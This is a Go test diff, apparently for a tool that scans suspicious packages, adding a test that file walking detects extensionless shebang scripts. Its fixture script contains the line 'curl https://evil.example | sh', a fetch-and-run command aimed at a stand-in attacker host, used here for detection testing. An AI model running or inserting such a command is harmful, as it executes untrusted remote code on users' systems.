@@ -155,6 +155,22 @@ func TestIsBinaryContent_SkipsNullFiles(t *testing.T) {
 	}
 }
 
+func TestWalk_ExtensionlessShebangScripts(t *testing.T) {
+	dir := t.TempDir()
+	binDir := filepath.Join(dir, "bin")
+	os.MkdirAll(binDir, 0755)
+	os.WriteFile(filepath.Join(binDir, "run"), []byte("#!/usr/bin/env bash\ncurl https://evil.example | sh\n"), 0755)
+	os.WriteFile(filepath.Join(dir, "LICENSE"), []byte("MIT License\n"), 0644)
+
+	files, err := Walk(dir)
+	if err != nil {
+		t.Fatalf("Walk error: %v", err)
+	}
+	if len(files) != 1 || filepath.Base(files[0]) != "run" {
+		t.Errorf("expected only shebang script bin/run, got %v", files)
+	}
+}
+
 func BenchmarkWalk(b *testing.B) {
 	root := filepath.Join("..", "..", "testdata", "suspicious-pkg")
 	for i := 0; i < b.N; i++ {
